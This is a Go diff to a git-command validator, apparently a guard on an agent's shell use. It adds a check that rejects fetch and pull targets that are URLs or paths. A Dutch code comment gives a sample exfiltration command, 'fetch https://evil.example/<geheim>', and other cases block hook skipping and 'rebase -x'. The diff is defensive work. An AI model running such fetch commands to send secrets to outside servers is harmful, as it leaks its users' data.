@@ -116,6 +116,12 @@ func Check(args []string) (Verdict, error) {
 		return Verdict{}, errors.New("commit -n skips the hooks; that is not allowed (give -m and the message as separate arguments)")
 	case sub == "rebase" && hasShort(rest, "x"):
 		return Verdict{}, errors.New("rebase -x runs commands; that is not allowed")
+	case sub == "fetch" || sub == "pull":
+		if err := checkFetchTarget(sub, rest); err != nil {
+			return Verdict{}, err
+		}
+
+		return Verdict{Class: ClassChange}, nil
 	case slices.Contains(changing, sub):
 		return Verdict{Class: ClassChange}, nil
 	}
@@ -262,6 +268,22 @@ func checkConfig(rest []string) (Verdict, error) {
 	}
 
 	return Verdict{}, errors.New("only reading the config is allowed (config --get, --list)")
+}
+
+// checkFetchTarget weigert bij fetch en pull een argument dat een adres is in plaats van de naam van
+// een remote of branch: `fetch https://evil.example/<geheim>` of `pull host:pad` maakt verbinding met
+// elke server, en URL, pad of query is dan een kanaal naar buiten. Het zijn alle positionele
+// argumenten die gecontroleerd worden, want de waarde van een optie (`--depth 5`) is ook zo'n
+// argument en we weten niet welke de repository is. Een refspec met ":" kan hierdoor niet; een
+// branchnaam met "/" wel.
+func checkFetchTarget(sub string, rest []string) error {
+	for _, name := range positional(rest) {
+		if strings.Contains(name, "://") || strings.ContainsAny(name, ":\\") || strings.HasPrefix(name, ".") || strings.HasPrefix(name, "/") {
+			return fmt.Errorf("%s takes the name of a remote of this repository, not a URL or path: %q", sub, cut(name, 80))
+		}
+	}
+
+	return nil
 }
 
 func checkRemote(rest []string) (Verdict, error) {
